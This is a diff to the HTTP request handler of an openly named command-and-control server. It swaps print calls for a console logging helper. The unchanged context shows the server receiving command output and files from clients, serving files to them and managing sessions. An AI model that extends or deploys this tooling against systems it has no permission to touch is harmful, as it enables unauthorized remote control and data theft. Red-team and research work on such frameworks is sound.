@@ -4,6 +4,7 @@ from urllib.parse import parse_qs, unquote, unquote_plus, urlparse
 import os
 from os import path
 from c2.crypto.encryption import create_cipher
+from c2.server import console
 from config import ConfigError
 
 # Fallback when server.max_upload_bytes is absent or unusable. 64 MiB is generous
@@ -94,7 +95,7 @@ class C2Handler(BaseHTTPRequestHandler):
         elif self._match_path("file_request"):
             self._handle_file_request()
         else:
-            print(f"{self.client_address[0]} accessed {self.path} via GET")
+            console.say(f"{self.client_address[0]} accessed {self.path} via GET")
             self._http_response(404)
 
     def _handle_cmd_request(self):
@@ -103,7 +104,7 @@ class C2Handler(BaseHTTPRequestHandler):
         try:
             client_str = self.cipher.decrypt(raw_client.encode()).decode()
         except Exception:
-            print(f"Failed to decrypt client identifier from {self.path}")
+            console.say(f"Failed to decrypt client identifier from {self.path}")
             self._http_response(400)
             return
 
@@ -126,7 +127,7 @@ class C2Handler(BaseHTTPRequestHandler):
                 # Drop the whole record, not just the name: leaving last_seen and
                 # any queued commands behind resurrects a dead id in `sessions`.
                 self.session_mgr.kill_session(session_id, reason="client kill")
-                print(f"{account}@{hostname} has been killed.")
+                console.say(f"{account}@{hostname} has been killed.")
         else:
             self._http_response(404)
 
@@ -136,7 +137,7 @@ class C2Handler(BaseHTTPRequestHandler):
         try:
             filepath = self.cipher.decrypt(raw_filepath.encode()).decode()
         except Exception:
-            print(f"Failed to decrypt filepath from {self.path}")
+            console.say(f"Failed to decrypt filepath from {self.path}")
             self._http_response(400)
             return
 
@@ -145,7 +146,7 @@ class C2Handler(BaseHTTPRequestHandler):
                 self._http_response(200)
                 self.wfile.write(self.cipher.encrypt(f.read()))
         except (FileNotFoundError, OSError):
-            print(f"{filepath} not found on server.")
+            console.say(f"{filepath} not found on server.")
             self._http_response(404)
 
     def do_POST(self):
@@ -161,13 +162,13 @@ class C2Handler(BaseHTTPRequestHandler):
             self.session_mgr.active_cwd = new_cwd
             self._log_response(new_cwd)
         else:
-            print(f"{self.client_address[0]} accessed {self.path} via POST")
+            console.say(f"{self.client_address[0]} accessed {self.path} via POST")
             self._http_response(404)
 
     def _record_output(self, request_type: str) -> None:
         """Read a response POST, print it, and pair it with its command row."""
         data = self._handle_post_data(request_type)
-        print(data)
+        console.say(data)
         self._log_response(data)
 
     def _log_response(self, data: str) -> None:
@@ -192,7 +193,7 @@ class C2Handler(BaseHTTPRequestHandler):
         if self._match_path("file_upload"):
             content_length = self.headers.get("Content-Length")
             if not content_length:
-                print("Missing Content-Length in PUT")
+                console.say("Missing Content-Length in PUT")
                 self._http_response(400)
                 return
 
@@ -201,7 +202,7 @@ class C2Handler(BaseHTTPRequestHandler):
             try:
                 file_length = int(content_length)
             except (TypeError, ValueError):
-                print(f"Invalid Content-Length in PUT: {content_length!r}")
+                console.say(f"Invalid Content-Length in PUT: {content_length!r}")
                 self._http_response(400)
                 return
 
@@ -213,7 +214,7 @@ class C2Handler(BaseHTTPRequestHandler):
             # single request can ask the server to buffer gigabytes and take it down.
             limit = self._max_upload_bytes()
             if limit and file_length > limit:
-                print(
+                console.say(
                     f"Refusing upload of {file_length} bytes "
                     f"(limit {limit}) from {self.client_address[0]}"
                 )
@@ -230,7 +231,7 @@ class C2Handler(BaseHTTPRequestHandler):
             try:
                 filename = self.cipher.decrypt(encrypted_filename.encode()).decode()
             except Exception:
-                print(f"Failed to decrypt filename from {self.path}")
+                console.say(f"Failed to decrypt filename from {self.path}")
                 self._http_response(400)
                 return
 
@@ -241,7 +242,7 @@ class C2Handler(BaseHTTPRequestHandler):
             try:
                 plaintext = self.cipher.decrypt(raw_data)
             except Exception:
-                print(f"Failed to decrypt file data for {incoming_file}")
+                console.say(f"Failed to decrypt file data for {incoming_file}")
                 self._http_response(400)
                 return
 
@@ -253,7 +254,7 @@ class C2Handler(BaseHTTPRequestHandler):
                     f.write(plaintext)
                 os.replace(tmp_file, incoming_file)
             except OSError as exc:
-                print(f"Unable to write {incoming_file}: {exc}")
+                console.say(f"Unable to write {incoming_file}: {exc}")
                 try:
                     os.unlink(tmp_file)
                 except OSError:
@@ -262,9 +263,9 @@ class C2Handler(BaseHTTPRequestHandler):
                 return
 
             self._http_response(200)
-            print(f"{incoming_file} has been written to server.")
+            console.say(f"{incoming_file} has been written to server.")
         else:
-            print(f"{self.client_address[0]} accessed {self.path} via PUT")
+            console.say(f"{self.client_address[0]} accessed {self.path} via PUT")
             self._http_response(404)
 
     def _max_upload_bytes(self) -> int:
@@ -278,13 +279,13 @@ class C2Handler(BaseHTTPRequestHandler):
         try:
             return max(0, int(value))
         except (TypeError, ValueError):
-            print(f"Invalid max_upload_bytes {value!r}; using {DEFAULT_MAX_UPLOAD_BYTES}")
+            console.say(f"Invalid max_upload_bytes {value!r}; using {DEFAULT_MAX_UPLOAD_BYTES}")
             return DEFAULT_MAX_UPLOAD_BYTES
 
     def _handle_post_data(self, request_type: str = "response") -> str:
         content_length = self.headers.get("Content-Length")
         if not content_length:
-            print("Missing Content-Length in POST")
+            console.say("Missing Content-Length in POST")
             return ""
 
         self._http_response(200)
@@ -303,7 +304,7 @@ class C2Handler(BaseHTTPRequestHandler):
         try:
             return self.cipher.decrypt(client_data.encode()).decode()
         except Exception:
-            print("Failed to decrypt POST data")
+            console.say("Failed to decrypt POST data")
             return ""
 
     def _http_response(self, code: int):
